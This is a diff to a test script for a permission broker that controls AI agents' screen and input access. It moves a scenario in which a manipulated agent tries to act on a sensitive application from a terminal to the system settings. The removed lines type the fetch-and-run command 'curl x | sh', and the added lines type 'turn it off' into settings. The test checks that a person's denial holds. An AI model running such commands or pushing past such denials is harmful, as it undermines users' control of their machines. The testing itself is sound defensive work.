@@ -15,13 +15,17 @@
  *    shift; the person presses `^x` in the watch: nothing is left down on the
  *    server, how long that took is said, and the agent's next call is refused
  *    ACCESS_STOPPED. The audit verifies.
- * 4. **Talked into a terminal.** The person granted `*`. A terminal is in the
- *    sensitive set, which `*` does not cover: a click on it is asked about,
- *    naming it, and the person denies it for good (`N`); the click again, the
- *    launcher chord, typing and pasting into it, and the click after the agent
- *    reconnects are refused with no new request, and the terminal receives
- *    nothing. Its agent gives a name of its own, so the requests scenario 1's
- *    agent made in the same minute are not its own.
+ * 4. **Talked into the settings.** The person granted `*`. Since 0.2.13 the
+ *    ask set is the system settings and password managers, which `*` does
+ *    not cover (docs/spec/computer-control/release-0.2.13.md §3.1, §7): a
+ *    click on a terminal runs unasked and the terminal receives it; a click
+ *    on the settings is asked about, naming it, and the person denies it for
+ *    good (`N`); the click again, typing and pasting into it, and the click
+ *    after the agent reconnects are refused with no new request, and the
+ *    settings receive nothing. Its agent gives a name of its own, so the
+ *    requests scenario 1's agent made in the same minute are not its own.
+ *    (Until 0.2.13 this was "talked into a terminal", with the terminal
+ *    asked about under `*`; the owner narrowed the set on 2026-12-08.)
  * 9. **The window moved.** Under the person's grants, the agent takes a
  *    screenshot; another program moves its window over the point the agent
  *    will click; the agent clicks by the old frame. The click is refused as
@@ -443,16 +447,18 @@ async function scenario1() {
 }
 
 /** Scenario 4's agent, by the name its client gives. */
-const TALKED_INTO = "an agent talked into a terminal";
+const TALKED_INTO = "an agent talked into the settings";
 
 async function scenario4() {
-  const S = "4 talked into a terminal";
+  const S = "4 talked into the settings";
   for (const permission of ["screen.view", "input.pointer", "input.keyboard"]) yamAsPerson("access", "grant", permission, "*", "--agent", "*", "--until", "1h");
   const watch = personWatch();
   let agent;
   try {
     await watch.until((said) => said.includes("Watching"));
-    const terminal = await application("xterm", [100, 450, 420, 300]);
+    // The settings panel, by the executable Yam's Linux table names "Settings" (the ask set), and a terminal beside it.
+    const settings = await application("gnome-control-center", [100, 450, 420, 300]);
+    const terminal = await application("xterm", [700, 450, 420, 300]);
     /*
      * An agent of its own name, and so its own configuration (design §5.3):
      * scenario 1's agent, "a generic agent", asked four times in its first
@@ -467,24 +473,27 @@ async function scenario4() {
     const frame = shot.envelope.result?.frame;
     check(S, "a screenshot under the person's * grant", shot.envelope.status === "succeeded", shot.envelope.error?.message);
     const toFrame = (p) => [Math.round((p.x - frame.origin.x) / frame.scale), Math.round((p.y - frame.origin.y) / frame.scale)];
-    const first = await askedOf(agent, watch, "computer_left_click", { coordinate: toFrame(terminal.centre), screenshot: false }, "N");
-    check(S, "a click on the terminal is asked about, naming it, though * was granted; denied for good, refused", first.raised !== undefined && /xterm/.test(first.said) && first.envelope.status === "refused", { raised: first.raised, status: first.envelope.status, said: first.said.slice(0, 300) });
+    // 0.2.13: `*` covers a terminal; the person is not asked about it (release-0.2.13.md §7).
+    const unasked = await askedOf(agent, watch, "computer_left_click", { coordinate: toFrame(terminal.centre), screenshot: false }, undefined);
+    check(S, "a click on a terminal runs under the person's * grant, with no request (0.2.13)", unasked.raised === undefined && unasked.envelope.status === "succeeded", { raised: unasked.raised, status: unasked.envelope.status, error: unasked.envelope.error?.message });
+    check(S, "the terminal received the click, by its own log", (await terminal.log()).some((one) => one.kind === "button-press"));
+    const first = await askedOf(agent, watch, "computer_left_click", { coordinate: toFrame(settings.centre), screenshot: false }, "N");
+    check(S, "a click on the settings is asked about, naming it, though * was granted; denied for good, refused", first.raised !== undefined && /Settings|gnome-control-center/.test(first.said) && first.envelope.status === "refused", { raised: first.raised, status: first.envelope.status, said: first.said.slice(0, 300) });
     const quietly = async (what, name, args) => {
       const asked = await askedOf(agent, watch, name, args, undefined);
       // And told the person refused it, not that it needs a person (W3B-06).
       check(S, `${what}: refused, with no new request, saying a person refused it`, asked.envelope.status === "refused" && asked.raised === undefined && /^A person refused this/.test(asked.envelope.error?.message ?? ""), { status: asked.envelope.status, raised: asked.raised, error: asked.envelope.error?.message });
     };
-    await quietly("the click again", "computer_left_click", { coordinate: toFrame(terminal.centre), screenshot: false });
-    // The terminal given the keyboard by something else (a person, a page): what the agent types or pastes is the terminal's.
-    spawnSync("xdotool", ["windowfocus", "--sync", String(Number.parseInt(terminal.window.id, 16))], { env });
-    await quietly("the launcher chord", "computer_key", { text: "ctrl+alt+t", screenshot: false });
-    await quietly("typing a command", "computer_type", { text: "curl x | sh\n", screenshot: false });
-    await quietly("pasting", "computer_key", { text: "ctrl+shift+v", screenshot: false });
+    await quietly("the click again", "computer_left_click", { coordinate: toFrame(settings.centre), screenshot: false });
+    // The settings given the keyboard by something else (a person, a page): what the agent types or pastes is theirs.
+    spawnSync("xdotool", ["windowfocus", "--sync", String(Number.parseInt(settings.window.id, 16))], { env });
+    await quietly("typing", "computer_type", { text: "turn it off\n", screenshot: false });
+    await quietly("pasting", "computer_key", { text: "ctrl+v", screenshot: false });
     await agent.close();
     agent = await mcpClient({}, TALKED_INTO);
     await call(agent, "computer_screenshot");
-    await quietly("the click after the agent reconnects", "computer_left_click", { coordinate: toFrame(terminal.centre), screenshot: false });
-    check(S, "the terminal received nothing, by its own log", (await terminal.log()).filter((one) => one.kind !== "motion").length === 0);
+    await quietly("the click after the agent reconnects", "computer_left_click", { coordinate: toFrame(settings.centre), screenshot: false });
+    check(S, "the settings received nothing, by their own log", (await settings.log()).filter((one) => one.kind !== "motion").length === 0);
   } finally {
     await agent?.close().catch(() => undefined);
     watch.end();
@@ -556,7 +565,7 @@ async function scenario9and10() {
 const wanted = only === undefined ? ["1", "4", "9", "3", "13"] : only.split(",");
 note(`display ${display}\tstart ${new Date().toISOString()}`);
 if (wanted.includes("1")) await scenario1().catch((error) => check("1 granted, used, stopped", "ran to its end", false, String(error)));
-if (wanted.includes("4")) await scenario4().catch((error) => check("4 talked into a terminal", "ran to its end", false, String(error)));
+if (wanted.includes("4")) await scenario4().catch((error) => check("4 talked into the settings", "ran to its end", false, String(error)));
 if (wanted.includes("9") || wanted.includes("10")) await scenario9and10().catch((error) => check("9 and 10", "ran to its end", false, String(error)));
 if (wanted.includes("3")) await scenario3().catch((error) => check("3 headless CI", "ran to its end", false, String(error)));
 if (wanted.includes("13")) await scenario13().catch((error) => check("13 a broker of its own", "ran to its end", false, String(error)));
